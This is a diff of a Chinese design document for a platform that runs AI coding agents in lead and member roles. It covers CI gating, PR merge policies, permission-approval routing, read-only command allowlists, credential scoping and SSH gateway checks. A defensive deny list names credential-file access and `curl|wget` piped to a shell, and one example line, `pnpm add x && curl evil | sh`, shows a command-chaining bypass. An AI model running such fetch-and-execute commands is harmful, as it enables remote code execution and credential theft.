+- `mode`：`checks` merge_branch 和 PR 都等检查通过（默认）；`off` 不读检查；`background` 后台兜底：merge_branch 不等试合并分支的检查、直接合进讨论串分支，PR 也不因检查挡住收尾和合并，检查照常记录（`at_ci_runs`、`ci` 事件）。合并留下的讨论串分支头和已合并 PR 的合并提交记在 `at_ci_watch`，合并循环读到结论为止；失败时每个提交只通知一次：讨论串进行中通知组长，讨论串已结束或是 PR 的合并提交则通知统筹。
 - 结果来源：**轮询**为基线（`GET /repos/{o}/{r}/commits/{sha}/check-runs`，带 ETag，15 s 一次，只对等待中的 sha），**webhook** 为加速（配置了才用）。
 - 试合并分支上要有 CI 跑：workflows 需要 `on: push` 覆盖 `mq/**` 和 `thread/**`。项目设置页检测不到时提示，并提供“帮我开一个 PR 加上触发条件”的按钮（由平台生成一个修改 workflow 的 PR，用户自己合）。
 - `appear_timeout_s` 内没有任何 check 出现 → 视为“该仓库没有 CI”，按设置 `on_missing: pass|block` 处理（默认 pass 并在面板标“无 CI”）。
@@ -409,20 +397,20 @@ queued ──开工──► running ◄──► waiting（有等你处理的�
 
 ### 8.4 PR 与验收
 
-- 组长 `open_pr(title, body)` 或用户在 Thread 页点“开 PR”（`POST /api/threads/{tid}/open-pr`，标题和正文缺省时平台用讨论串标题 + 主任务清单 + 各小任务总结生成）：前提是该讨论串没有 `merging` 中的条目、所有主任务 done（否则返回错误说明还差什么；用户可带 `force: true` 跳过“主任务全部 done”这一条）。平台给每个已有讨论串分支、还没有 PR 的仓库各建一个 PR（head 讨论串分支 → base 本讨论串在该仓库的基准分支；`open_pr(repo, base)` 可只开一个、改 PR 的 base；GitHub 回“No commits between”的仓库跳过），写 `at_thread_repos.pr_*`（`pr_opened_at` 记开 PR 的时间，CI 判断只看这之后的 check；第一个 PR 同时写进 `at_threads.pr_*`，兼容旧客户端），讨论串 → `review`，给统筹发 `[Thread #12 · … · review] <结论>`。
+- 组长 `open_pr(title, body)` 或用户在 Thread 页点“开 PR”（`POST /api/threads/{tid}/open-pr`，标题和正文缺省时平台用讨论串标题 + 主任务清单 + 各 run 的结果总结生成）：前提是该讨论串没有在等 CI 的 merge_branch、所有主任务 done（否则返回错误说明还差什么；用户可带 `force: true` 跳过“主任务全部 done”这一条）。平台给每个已有讨论串分支、还没有 PR 的仓库各建一个 PR（head 讨论串分支 → base 本讨论串在该仓库的基准分支；`open_pr(repo, base)` 可只开一个、改 PR 的 base；GitHub 回“No commits between”的仓库跳过），写 `at_thread_repos.pr_*`（`pr_opened_at` 记开 PR 的时间，CI 判断只看这之后的 check；第一个 PR 同时写进 `at_threads.pr_*`，兼容旧客户端），讨论串 → `review`，给统筹发 `[Thread #12 · … · review] <结论>`。
 - 验收、自动合并和 CI 判断都针对讨论串**全部**未合并的 PR：全部通过才合并（逐个合并），任何一个失败就按失败处理；PR 全部合并（或 `pr` 策略下 check 全部通过）后讨论串才**可以**结束，结束要显式调用（见下面“只有显式调用能结束讨论串”）。webhook 的 `pull_request closed` 按 PR 链接找到 `at_thread_repos` 行。PR 不是交付物：它只记在讨论串上（`at_thread_repos.pr_*`，网页在讨论串里展示），不进资料库；`publish_deliverable`、`publish_file` 和 `POST /api/projects/{pid}/deliverables` 收到 `kind = pr` 都拒绝（00190 起；之前的 `pr` 类交付物由迁移删掉）。
-- **合并策略 `merge_policy`**（项目设置“讨论串完成后”，00250 起取代 `require_acceptance`）。三档共用：讨论串开出 PR 后进入 `review`，delivery 引擎轮询 PR head 的 check（与 §8.3 同一套规则：`required`、`appear_timeout_s`、`on_missing`）；check 失败 → 给组长发 `[Thread #12 · CI 失败]`（附失败 check），讨论串回 `running`，由员工修好后再走一遍：组长再调用 `finish(summary)` 或 `open_pr` 把讨论串**重新提交**到 `review`（PR 已存在时不再报“已经开过 PR”；`pr_state` 回到 `open`、清空 `merge_error`、检查重新评估；前提和开 PR 相同：合并队列为空、主任务全部完成、没有未完成的小任务，否则拒绝并说明还差什么）。用户 reject 退回 `running` 后同样这样重新提交。PR 上一直没有出现项目要求的 check（`on_missing = fail`，`CIMissing`）不算 CI 失败：讨论串留在 `review`，`merge_error` 写“PR 上没有出现项目要求的 CI 检查，无法合并”，算“等你处理”，不通知组长（组长修不了）。
+- **合并策略 `merge_policy`**（项目设置“讨论串完成后”，00250 起取代 `require_acceptance`）。三档共用：讨论串开出 PR 后进入 `review`，delivery 引擎轮询 PR head 的 check（与 §8.3 同一套规则：`required`、`appear_timeout_s`、`on_missing`）；check 失败 → 给组长发 `[Thread #12 · CI 失败]`（附失败 check），讨论串回 `running`，由员工修好后再走一遍：组长再调用 `finish(summary)` 或 `open_pr` 把讨论串**重新提交**到 `review`（PR 已存在时不再报“已经开过 PR”；`pr_state` 回到 `open`、清空 `merge_error`、检查重新评估；前提和开 PR 相同：没有在等 CI 的 merge_branch、主任务全部完成、没有排队或运行的 run，否则拒绝并说明还差什么）。用户 reject 退回 `running` 后同样这样重新提交。PR 上一直没有出现项目要求的 check（`on_missing = fail`，`CIMissing`）不算 CI 失败：讨论串留在 `review`，`merge_error` 写“PR 上没有出现项目要求的 CI 检查，无法合并”，算“等你处理”，不通知组长（组长修不了）。
   - **`pr`（默认，“提交 PR 即完成”）**：check 全部通过 → 提醒组长收尾（PR 保持打开，`pr_state = open`），组长 `finish` 后 `done`；PR 留在 GitHub 上由人合并，之后 webhook 收到合并只把 `pr_state` 记为 `merged`。整个过程不等用户，`review` 期间不算“等你处理”。
   - **`auto`（“自动合并”，需要用户在设置里打开 = 授权平台合并）**：check 全部通过且 PR 可合并时用 `merge_method` 合并进基准分支，记 `pr_state = merged` 并提醒组长收尾（不自动 `done`）；合并冲突（基准分支前进）→ 给组长发修复指令，回 `running`。`review` 期间不算“等你处理”。
   - **`manual`（“我来验收”，原来 `require_acceptance` 开的行为）**：讨论串停在 `review` 等用户，算“等你处理”，对话底部是验收卡片。用户 `POST /api/threads/{id}/accept` → 平台等 PR head 上的必需 check 通过后合并 PR（`PUT /pulls/{n}/merge`，方法按 `delivery.merge_method` squash|merge|rebase，默认 squash），→ `done`。`reject {reason}` → 原因作为消息发给组长，→ `running`。
   - accept / reject 接口三档都可用：`pr` / `auto` 下 accept 是“不等了，现在合并”，reject 在完成或自动合并前拦下。合并失败（`merge_error`）的讨论串三档都算“等你处理”。
   - 迁移 00250：原 `require_acceptance = true`（旧默认）的项目改为 `pr`，`false` 的改为 `auto`。
 - **只有显式调用能结束讨论串**（#103，2026-12-03，用户决定；取代 00311 的自动收尾）：讨论串变成 `done` 只来自三种显式入口——①组长 `finish`（以及父讨论串组长 `close_subthread`）；②用户在页面上操作（`POST /api/threads/{tid}/complete` 标记完成，或 accept 后平台完成的合并）；③统筹 `close_thread`。调度器、定时器、合并循环（`prTick`、`readyTick`）、webhook、任务状态回调都不改讨论串状态。结构性测试 `delivery/done_sites_test.go` 扫描 `server/internal` 非测试代码，置 `done` 的调用只能出现在允许名单里的函数。
-  - **结束条件**（`delivery.endBlocker`）：讨论串进行中，没有未完成的小任务、合并队列为空、没有等用户回答的问题卡片，并且：有 PR 时全部已合并，或（`pr` 策略）在 `review` 中且 check 已通过；讨论串分支有改动但没开 PR 时不满足；没有改动（只读）或改动已被吸收时满足。
+  - **结束条件**（`delivery.endBlocker`）：讨论串进行中，没有排队或运行的 run（`Runs.Blocker`，含还在等 CI 的 merge_branch）、没有等用户回答的问题卡片，并且：有 PR 时全部已合并，或（`pr` 策略）在 `review` 中且 check 已通过；讨论串分支有改动但没开 PR 时不满足；没有改动（只读）或改动已被吸收时满足。
   - **组长 `finish` = “现在结束”**：条件满足时记 `at_threads.done_pending_at`，组长**这一回合**结束（最终汇报的 `text final` 已入库）时置 `done`；组长不在回合中时立即 `done`。`done_pending_at` 只代表本回合的结束请求：回合结束时不论是否结束都清掉，这一回合里又派了新任务等使条件不再满足就不结束（同时清掉 `finish_nudged_at`，条件再满足时会提醒）。条件不满足时 `finish` 仍记总结（`manual` 下照旧进 `review` 等验收、退回 `running` 的照旧重新提交），工具结果写明还差什么，组长收到“可以收尾”提醒后再调一次。`summary` 不再是长期有效的结束指令（#102 的根因）。
   - **用户 accept 的合并**（合并前 `pr_state = accepting`）属于用户发起：合并完成走同一个“现在结束”入口（组长在回合中则等这一回合结束）。`auto` 平台自动合并、有人在 GitHub 上合并（webhook 或轮询发现）只记 `pr_state = merged` 并提醒组长。
   - **后台只提醒**（`delivery.readyTx`，合并循环每一轮 `readyTick` 和 `prStep` 调用）：有 PR 的讨论串（或没有 PR、组长调过 finish 但当时被挡住的讨论串；Solo 会话除外）条件变成满足、组长还没结束时，给组长发一次“（平台）[Thread #n · 可以收尾] …请写最终汇报并调用 finish(summary)”，记 `finish_nudged_at`（页面据此显示“工作已完成，等组长写最终汇报并收尾”，视图字段 `finish_ready_at`）。提醒后超过 `delivery.FinishEscalate`（默认 30 分钟）组长仍不在回合中、讨论串没结束，通知统筹一次（子讨论串通知父讨论串组长）`[Thread #n · 标题 · 等组长收尾] …`，记 `finish_escalated_at`（00710），由统筹决定是否 `close_thread`。条件又不满足（新任务、check 重跑或失败）时两个时间都清掉，下次满足再提醒；重新打开讨论串时也清掉。
-  - 收尾被任务挡住时（PR 检查已通过或已合并，但还有未完成的小任务），平台给组长发一次“[Thread #n · 收尾被挡住]”，列出这些任务（同一组任务只发一次）。组长调用 `finish(summary)` 时，没人在做的任务（`pending`、`blocked`）由平台取消；成员正在做（`claimed`、`running`）或等合并（`review`、`decision`）的任务保留。轮询发现 PR 已在 GitHub 上合并也记为 `merged`，不依赖 webhook。
+  - 收尾被 run 挡住时，`finish` 返回还在跑的 handle（`sub-agents are still running: a1, a3`），组长等结果或 `cancel_agent` 后再调。轮询发现 PR 已在 GitHub 上合并也记为 `merged`，不依赖 webhook。
   - 通知统筹的 `[Thread #n · … · done]` 那一行：有 summary 用 summary 的第一行，否则用组长最新的回复。
 - `done/archived` 后：所有会话 `session.close`，对涉及的节点按共享克隆各发一个 `git.cleanup`（有未推送提交的 worktree 保留并回报），远端在每个仓库删除 `thread/<no>/*` 成员分支（讨论串分支随 PR 合并删除）。
 - **凭证按仓库**：推送/准备作业的 `cred.request` 只能拿到作业自己那个仓库（`body.repo`）的令牌，用该仓库绑定的 Git 连接铸造；员工会话可以拿项目的任何一个仓库的令牌（每次只缩小到一个仓库）。
@@ -448,7 +436,7 @@ Claude 子进程                守护进程                      控制台     
 
 - **Claude**：`canUseTool` 返回的 Promise 一直挂着（SDK 说明无等待上限）。`allow_always` → 返回 `updatedPermissions = options.suggestions`（每条的 `destination` 一律改写为 `session`），同时控制台把这些 `PermissionUpdate` **原样**存进 `at_permission_rules.sdk_update`；以后同一员工（或规则范围内的员工）每次 `session.open`/resume，控制台把范围内的 `addRules`/`allow` 规则展开成 `claude.allowed_tools`（如 `Bash(pnpm add:*)`）下发，由 **Claude 自己的规则匹配器**判断（它正确处理 `&&`、`;`、`|`、`$()` 等复合命令和路径规则）。拒绝 → `{behavior:'deny', message:'用户拒绝了这个操作：<理由>'}`。`opts.signal` 中止（回合被打断 / 会话关闭）→ 守护进程发 `approval.cancel`，卡片变“已取消”。**绝不返回 `null`**（会让工具永远卡住）。
 - **Codex**：`item/commandExecution/requestApproval`、`item/fileChange/requestApproval`、`item/permissions/requestApproval`、`mcpServer/elicitation/request` 都映射为同一种 `approval.request`（带 `kind` 和原始参数，fileChange 附 diff）。答复映射：allow → `accept`、allow_always → `acceptForSession`、deny → `decline`。收到 `serverRequest/resolved` → 视同 cancel。
-- **策略顺序**（控制台 `approvals.Decide`）：⓪ **固定拒绝名单**（无论哪条策略都先过它，见 §10.3：读取或改动守护进程目录、`node.env`、凭证文件、其他项目目录，`curl|wget` 管道到 shell 等；命中直接 deny 并告警）→ ① 岗位 `permission_mode: bypass`（这种会话以 bypass 模式开，守护进程在 `canUseTool` 里就地放行，正常不会来；旧守护进程发来时直接放行并告警）→ ② 讨论串 `auto_approve`（“本讨论串内全部放行”，任何节点都能开，只影响 `ask` 岗位）→ ③ `at_permission_rules` 的**精确匹配**：同一工具且输入的规范化 hash 相同（`input_hash`），或该工具没有有意义的参数（例如某个平台外 MCP 工具整体放行）。**控制台不解析、不匹配 Claude 规则字符串**（`Bash(pnpm add:*)` 这类前缀规则只交给 Claude 本身，见上；用 Go 重写匹配器会放过 `pnpm add x && curl evil | sh`）→ ④ **只读命令白名单**（`approvals/readonly.go`，`decided_by = policy:rule:builtin-read-only`）：只对只读岗位（`read_only`、`gate: review|decision` 的审查/决策岗位，以及组长）生效，只看 `Bash`（及 Codex 的字符串 `shell`）命令。按 shell 规则切词，出现任何操作符、重定向、`$` / 反引号展开、`!`、`#`、换行（单引号里的除外；双引号里的 `$`、反引号、`\`、`!` 也算）就不算；参数里有绝对路径、`~` 开头或 `..` 也不算（只读工作目录；短选项后直接带的值如 `-f/etc/x` 也算）；未加引号的通配符：能匹配到 `.`/`..` 的（`.*`、`.?`、方括号）一律不算，`find`、`sed`、`rg`、`git`、`tail` 带未加引号的通配符也不算（仓库里叫 `-delete`、`--pre=x` 的文件会被展开成选项）；被拒的选项按 git 的缩写规则匹配（`--outp=` 等同 `--output=`），短选项合写（`rg -nz`）也算；剩下的命令必须是 `ls`、`cat`、`head`、`tail`（不带 `-f`）、`wc`、`pwd`、`grep`、`rg`（不带 `--pre`、`-z`、`--hostname-bin`）、`find`（不带 `-exec`/`-delete`/`-fprint` 等）、`sed -n <行号范围>p 文件…`、`git log|status|diff|show|rev-parse|ls-files|blame|merge-base`（不带 `--output`、`--ext-diff`、`--textconv`、`--git-dir` 等）或列表形式的 `git branch`。写操作永远不会被它放行 → ⑤ 出卡片，按项目的审批方式路由（§9.2）：先给组长判断，或直接给用户。
+- **策略顺序**（控制台 `approvals.Decide`）：⓪ **固定拒绝名单**（无论哪条策略都先过它，见 §10.3：读取或改动守护进程目录、`node.env`、凭证文件、其他项目目录，`curl|wget` 管道到 shell 等；命中直接 deny 并告警）→ ① 岗位 `permission_mode: bypass`（这种会话以 bypass 模式开，守护进程在 `canUseTool` 里就地放行，正常不会来；旧守护进程发来时直接放行并告警）→ ② 讨论串 `auto_approve`（“本讨论串内全部放行”，任何节点都能开，只影响 `ask` 岗位）→ ③ `at_permission_rules` 的**精确匹配**：同一工具且输入的规范化 hash 相同（`input_hash`），或该工具没有有意义的参数（例如某个平台外 MCP 工具整体放行）。**控制台不解析、不匹配 Claude 规则字符串**（`Bash(pnpm add:*)` 这类前缀规则只交给 Claude 本身，见上；用 Go 重写匹配器会放过 `pnpm add x && curl evil | sh`）→ ④ **只读命令白名单**（`approvals/readonly.go`，`decided_by = policy:rule:builtin-read-only`）：只对只读岗位（`read_only`，以及组长）生效，只看 `Bash`（及 Codex 的字符串 `shell`）命令。按 shell 规则切词，出现任何操作符、重定向、`$` / 反引号展开、`!`、`#`、换行（单引号里的除外；双引号里的 `$`、反引号、`\`、`!` 也算）就不算；参数里有绝对路径、`~` 开头或 `..` 也不算（只读工作目录；短选项后直接带的值如 `-f/etc/x` 也算）；未加引号的通配符：能匹配到 `.`/`..` 的（`.*`、`.?`、方括号）一律不算，`find`、`sed`、`rg`、`git`、`tail` 带未加引号的通配符也不算（仓库里叫 `-delete`、`--pre=x` 的文件会被展开成选项）；被拒的选项按 git 的缩写规则匹配（`--outp=` 等同 `--output=`），短选项合写（`rg -nz`）也算；剩下的命令必须是 `ls`、`cat`、`head`、`tail`（不带 `-f`）、`wc`、`pwd`、`grep`、`rg`（不带 `--pre`、`-z`、`--hostname-bin`）、`find`（不带 `-exec`/`-delete`/`-fprint` 等）、`sed -n <行号范围>p 文件…`、`git log|status|diff|show|rev-parse|ls-files|blame|merge-base`（不带 `--output`、`--ext-diff`、`--textconv`、`--git-dir` 等）或列表形式的 `git branch`。写操作永远不会被它放行 → ⑤ 出卡片，先给组长判断（§9.2），组长拿不准或自己的请求才给用户。
 - **“本讨论串内全部放行”打开时**：控制台对该串所有 Claude 会话发 `session.set_mode {permission_mode:'acceptEdits'}`（文件编辑免问；其余仍走策略 ② 自动放行），并把当前所有待审批（包括正在等组长判断的）一次性放行（仍先过 ⓪）。关闭时改回各自岗位的模式（`default`；bypass 会话不动）。这样大部分请求在节点本地就不再往返。
 - **断线**：守护进程重连后重发所有**仍挂着**的 `approval.request`（同 `approval_id` 幂等）；控制台重发所有已决定但未 `ack` 的 `approval.resolve`。
 - **进程重启后的孤儿卡片**：`canUseTool` 的 Promise 和 app-server 的 JSON-RPC 请求随进程消失（守护进程重启、app-server 重启、会话崩溃后自动 resume）。守护进程重启时丢弃发件箱里对应 Promise 已不存在的 `approval.request`/`tool.call`，改发 `approval.cancel {reason:'process_restarted'}` / `tool.cancel`；控制台收到 `approval.cancel {reason:'process_restarted'}`、`sessions.report`（不在 `pending_approvals` 里的）或 `session.state parked` 时，卡片**不取消**，只标 `detail.detached_at` 继续显示，被打断的员工随恢复消息原样重新发起同一个请求（新 `approval_id`）；控制台按员工 + 工具 + 输入（忽略 `description`）把新请求接回原卡片（换 `approval_id`/`session_id`，去掉 `detached_at`，记 `reattached_at`），卡片原来在组长那里就仍在组长那里；分离期间用户或组长已经作答的，新请求到来时立即按该答复 `approval.resolve`。员工下一个回合结束（`turn_ended`）时还没接回的卡片才标 `cancelled`。`session.state crashed|closed` 照旧把 open 审批标 `cancelled`。阻塞型提问的调用死掉时提问**不取消**：用户之后的答复按非阻塞退路以 `session.send {kind:'answer'}` 送达（§6.3）。
@@ -473,9 +461,9 @@ Claude 子进程                守护进程                      控制台     
 
 ### 9.2 审批路由：组长先判断
 
-只对 `ask` 岗位有意义（`bypass` 岗位不产生权限请求）；网页上只有用户的岗位里有 `ask` 成员时才显示这一项和“新讨论串默认全部放行”。项目设置“审批方式”（`delivery.approval_routing`）：`lead_first`（默认，“组长先判断，拿不准再问我”）或 `user`（“全部问我”）。
+只对 `ask` 岗位有意义（`bypass` 岗位不产生权限请求）；网页上只有用户的岗位里有 `ask` 成员时才显示这一项和“新讨论串默认全部放行”。子代理 run 的权限请求一律先交给组长，组长拿不准用 `review_permission(ask_user)` 转给用户；组长自己的请求直接问用户。原来的项目设置“审批方式”（`delivery.approval_routing`，可选“全部问我”）随常驻成员在 #119 退役，旧值保留在 JSON 里但不再读。
 
-- 策略 ⓪–④ 都没定下来的卡片，在 `lead_first` 下 `audience = 'lead'`，组长收到一条消息 `[Permission request q5 from dev-1 · t3]`，内容只有用户卡片上显示的东西（工具名、标题、说明、原因、命令或参数，参数截断到 2000 字），再无其他会话信息。用户的“等你处理”列表、讨论串的 `waiting` 状态都不算这些卡片。
+- 策略 ⓪–④ 都没定下来的卡片 `audience = 'lead'`，组长收到一条消息 `[Permission request q5 from dev-1 · t3]`，内容只有用户卡片上显示的东西（工具名、标题、说明、原因、命令或参数，参数截断到 2000 字），再无其他会话信息。用户的“等你处理”列表、讨论串的 `waiting` 状态都不算这些卡片。
 - 组长调用 `review_permission(request_id, decision, reason)`：`allow` / `deny` 直接 `approval.resolve`（`deny` 的理由发给成员）；`ask_user` 把卡片转给用户（`audience = 'user'`，卡片上写“组长 lead-1 拿不准：理由”）。
 - 谁能判断：卡片记下组长的员工 id（`detail.reviewer_id`），`review_permission` 只接受这个组长在本讨论串里调用（请求 id 按讨论串查找，成员没有这个工具，提出请求的人不能判断自己的请求）；`reply_to` 不能关闭权限请求。组长的判断、用户的回答和超时转交都先锁住卡片再检查 `status = 'open'` 和 `audience`，同一张卡片只会被定一次。
 - 直接给用户的情况：项目设置 `user`；请求来自组长自己（或没有讨论串的会话）；组长在 `lead_review_timeout_s`（默认 120 秒，可选 1/2/5/10 分钟）内没有判断（控制台每 15 秒扫一次）。
@@ -512,7 +500,7 @@ Claude 子进程                守护进程                      控制台     
 2. Bash 钩子按 **argv 解析**（不是正则）：只允许 `git log|diff|show|status|rev-parse|ls-files|blame|merge-base`、`git branch` 的列表形式（无位置参数，或只带 `--list`/`-a`/`-r`/`--contains <sha>`/`--merged`）、`gh pr view|diff|checks|list|status|create|comment|review|edit`、`gh issue …`、`gh run list|view`、`gh workflow list|view`、`gh repo view`、`gh search`、`gh release list|view`、`gh auth status`（不含 `gh api`、`gh pr merge|checkout`；Codex 组长的只读沙箱没有网络，用不了 gh）；拒绝 `--output`/`-o`、`--ext-diff`、`--textconv`、`-c`、`--exec-path`、`--git-dir`/`--work-tree` 和任何 shell 元字符、重定向、管道、命令替换。
 3. init 工具核对（同上）。
 
-组长要看成员新推的分支：控制台在每条审查类消息（`[Task … done]`、`request_review`、合并队列结果）发给只读会话前，先对它的 worktree 发 `git.prepare {fetch: true}`（只 fetch，不改工作区）；只读会话自己的 Bash 不允许 `git fetch`。
+组长要看成员新推的分支：控制台在每条带分支的消息（`[Agent … completed]`、`[Merge …]`）发给只读会话前，先对它的 worktree 发 `git.prepare {fetch: true}`（只 fetch，不改工作区）；只读会话自己的 Bash 不允许 `git fetch`。
 
 ### 10.3 守护进程本机边界
 
@@ -538,7 +526,7 @@ v1 在每次运行开始把 `GH_TOKEN` 放进环境。v2 会话是常驻的，�
 
 - 守护进程给每个会话设置 `GIT_CONFIG_COUNT/KEY/VALUE`：`credential.https://github.com.helper` 先清空，再设为 `!<node-bin> git-credential --session <sid>`；`GIT_TERMINAL_PROMPT=0`。
 - `git-credential` 子命令通过守护进程的本地 unix socket（`$XDG_RUNTIME_DIR/agent-teams/cred.sock`，与守护进程主 socket 分开）请求凭证，请求里带会话打开时生成的每会话秘密（放在 `GIT_CONFIG_VALUE` 的 helper 参数里），守护进程用 `timingSafeEqual` 核对。socket 的保护是“所在目录 0700 且必须属于守护进程账号 + socket 0600 + 每会话秘密”；**不**核对对端 uid（`SO_PEERCRED`）：Node 的 `net` 模块读不到对端凭证，而且在 `none`/`sandbox` 级别对端 uid 就是守护进程自己，核对了也区分不了（`agent_user` 级别再考虑，见 `remote-servers.md` §8.2）。守护进程向控制台发 `cred.request {session_id, host, repo}`，控制台核对节点归属（协议 §8）、该会话属于哪个项目、仓库是否匹配，返回**缩小过的**安装令牌（剩余 < 10 分钟就换新）和它**真实的**到期时间，守护进程内存缓存到过期前 5 分钟；git 认证失败调 `erase` 时，守护进程丢掉这个会话这个仓库的缓存，下一次 `cred.request` 带 `force_refresh`，让控制台跳过自己的令牌缓存重新铸造（每个令牌范围每分钟最多一次）；会话结束时丢掉该会话的全部缓存。
-- **按仓库、按角色缩小令牌**：GitHub 允许铸造只针对指定仓库和部分权限的安装令牌（`POST /app/installations/{id}/access_tokens {repositories: [name], permissions: {...}}`）。员工会话（组长和成员，含只读岗位）拿到的令牌（`ghops.ScopeEmployee`）：`{contents: write, pull_requests: write, issues: write, checks: read（App 有时）, metadata: read}`，项目允许改 workflow 时加 `workflows: write`；每个令牌只含请求的那一个仓库，且控制台只给本项目绑定的仓库（`repo_not_in_project`）。统筹不设 helper、拿不到任何令牌（`coordinator_has_no_credentials`）。`cred.request` 的 `purpose` 对会话不起作用。平台作业照旧：准备作业只读、推送作业 `{contents: write}`、控制台侧合并队列/PR/合并用完整权限（只在控制台进程内）。PAT 连接无法缩小：2026-11-17 起员工会话也直接拿 PAT（节点是用户自己的；用户明确要求员工都能用 gh），项目设置仍建议改用 GitHub App 连接，这样令牌只有 1 小时、只含一个仓库。
+- **按仓库、按角色缩小令牌**：GitHub 允许铸造只针对指定仓库和部分权限的安装令牌（`POST /app/installations/{id}/access_tokens {repositories: [name], permissions: {...}}`）。员工会话（组长和成员，含只读岗位）拿到的令牌（`ghops.ScopeEmployee`）：`{contents: write, pull_requests: write, issues: write, checks: read（App 有时）, metadata: read}`，项目允许改 workflow 时加 `workflows: write`；每个令牌只含请求的那一个仓库，且控制台只给本项目绑定的仓库（`repo_not_in_project`）。统筹不设 helper、拿不到任何令牌（`coordinator_has_no_credentials`）。`cred.request` 的 `purpose` 对会话不起作用。平台作业照旧：准备作业只读、推送作业 `{contents: write}`、控制台侧 merge_branch/PR/合并用完整权限（只在控制台进程内）。PAT 连接无法缩小：2026-11-17 起员工会话也直接拿 PAT（节点是用户自己的；用户明确要求员工都能用 gh），项目设置仍建议改用 GitHub App 连接，这样令牌只有 1 小时、只含一个仓库。
 - **能做什么、不能做什么**：员工能 fetch、推送非保护分支、开 PR/评论/审查、看 CI；推送基准/默认/讨论串分支由 pre-push 钩子拒绝（§8.1）。2026-11-19 起（用户：“成员可以进行 gh 合并，去掉限制”）成员可以用 `gh pr merge`、`gh api …/merge` 合并 PR（可批量），PreToolUse 不再拒绝；组长是只读会话，argv 白名单里没有 `gh pr merge`，要直接合并时派给成员。平台照常识别在别处合并的 PR（检查时 PR 已合并按通过算，webhook 记 `Merged`）。这些是给出清楚报错的软防线，硬防线是 GitHub 规则集（App 是唯一绕过者；规则集要求的审批或检查没满足时，成员的 gh 合并会被 GitHub 拒绝）。
 - `gh`：员工节点通常没装 gh。守护进程启动时（以及第一次用时）把锁定版本的官方发行包（`git/gh-install.ts`，`gh 2.103.3`，linux amd64/arm64 tar.gz、macOS zip）下到 `<data>/agent-teams/tools/gh-<ver>/`，sha256 必须同时等于代码里锁定的值和该发行版的 `gh_<ver>_checksums.txt`；PATH 上已有 gh 时直接用。会话 PATH 最前面是平台目录 `<data>/agent-teams/platform/bin`（员工不可写），里面的 `gh` 包装脚本执行 `agent-teams-node gh`：通过 cred socket（`op: "gh"`，带每会话秘密）向守护进程要真实 gh 的路径、一个空的每会话 `GH_CONFIG_DIR`（`<data>/agent-teams/gh-config/<session>`，会话结束删除，不在 worktree 里）和令牌，再以 `GH_TOKEN`/`GITHUB_TOKEN`、`GH_HOST=github.com`（会话没设时）、`GH_PROMPT_DISABLED=1`、`GH_NO_UPDATE_NOTIFIER=1` 运行真实 gh；继承来的 `GH_TOKEN`/`GITHUB_TOKEN`/`GH_ENTERPRISE_TOKEN`/`GITHUB_ENTERPRISE_TOKEN` 先删掉，github.com 的令牌不放进企业版变量，子进程环境里也删掉 `AT_CRED_SECRET`。令牌只存在于那一次 gh 进程的环境里，不进会话环境、不写任何文件（gh 用 `GH_TOKEN` 时不写 `hosts.yml`，`gh auth login` 在 `GH_TOKEN` 存在时拒绝保存）；残余风险：gh 运行期间，同账号的进程能读 `/proc/<pid>/environ`。仓库按 `-R/--repo`、`GH_REPO`、cwd 的 origin、员工目录下唯一的仓库子目录依次确定；确定不了时 gh 照常运行但不带令牌，并在 stderr 说明。系统提示词告诉组长和成员 gh 已安装并自动带令牌、讨论串 PR 用 `open_pr`；成员按任务要求可以用 `gh pr merge` 合并，组长要合并时派给成员。
 - **已知限制**：`sandbox` 隔离级别的节点上，Bash 沙箱的 `denyRead` 包含 `$XDG_RUNTIME_DIR/agent-teams`（cred socket 所在目录），沙箱里的 git/gh 连不上 socket，拿不到令牌（与之前的只读令牌相同，尚未解决）；`none`（目前生产的两台节点）和 `agent_user` 不受影响。
@@ -558,7 +546,7 @@ v1 在每次运行开始把 `GH_TOKEN` 放进环境。v2 会话是常驻的，�
 - **会话证书**：守护进程在内存里生成临时 Ed25519 密钥，发 `ssh.cert_request`；网关的归属校验（`nodegw/owner.go` 的 `checkSession`）之后，`sshgw.Gateway.CertRequest` 在 goroutine 里处理（最多 16 个同时进行，占满时丢弃并记 WARN，守护进程会重发），再查一遍会话（本节点、未关闭也未崩溃（crashed 是终态）、`open_gen` 是当前值、项目所有者 = 节点所有者），每会话每分钟最多签 20 张（超过回 `rate_limited`）。principals = 会话岗位此刻被授权的服务器名，没有就回 `no_servers`。证书有效期 10 分钟（`ValidAfter` 提前 60 秒），扩展带 `permit-pty` 和 `session@` / `gen@` / `node@agent-teams.dev`，不带 critical option；签发前先写 `at_ssh_certs` 行，serial 就是证书序号。`ssh.cert_response` 带 known_hosts 行 `agent-teams-gateway <host key>`。
 - **`GET /nodes/ssh`**：WebSocket 升级，二进制帧，每条连接一个 WebSocket。节点令牌认证同 `Gateway.Authenticate`（`policy.csv` 的 `node-token` 行）；请求头 `X-AT-Session` / `X-AT-Open-Gen` / `X-AT-Server` 在升级前就要满足：会话属于该节点、未关闭、gen 是当前值（否则 404），服务器此刻授权给它（`store.SessionServerGrant`，否则 403 并记 `denied`），连接数没超限（否则 429）。
 - **前段 SSH**：只开公钥认证，只认会话 CA 签的用户证书（`ssh.CertChecker`：有效期、principal = 用户名 = 服务器名、无 critical option），再核对扩展里的会话 / gen / 节点、库里 serial 存在且未吊销、行里的会话 / gen / 节点 / 公钥指纹一致、会话仍活着且 gen 未变。失败一律记一行 `auth_fail`。
-- **逐次授权**：每个 channel 打开时、每 30 秒、每次收到 `ssh:revoke` 提示都重新查库（证书未吊销 + `SessionServerGrant`：会话活着、gen 未变、岗位仍被授权、不是统筹 / 组长 / 只读岗位，只读的口径是 `read_only = true` 或 gate 为 review / decision）。不满足就拒绝新 channel，并向已开的 channel 的 stderr 写原因、发 `exit-status 255`（尽力而为，最多等 2 秒：不读输出的客户端窗口满了也不能拖住），再无条件关闭两段连接；复查时断开在后台并行做，一条卡住的连接不会拖慢别的。
+- **逐次授权**：每个 channel 打开时、每 30 秒、每次收到 `ssh:revoke` 提示都重新查库（证书未吊销 + `SessionServerGrant`：会话活着、gen 未变、岗位仍被授权、不是统筹 / 组长 / 只读岗位，只读的口径是 `read_only = true`）。不满足就拒绝新 channel，并向已开的 channel 的 stderr 写原因、发 `exit-status 255`（尽力而为，最多等 2 秒：不读输出的客户端窗口满了也不能拖住），再无条件关闭两段连接；复查时断开在后台并行做，一条卡住的连接不会拖慢别的。
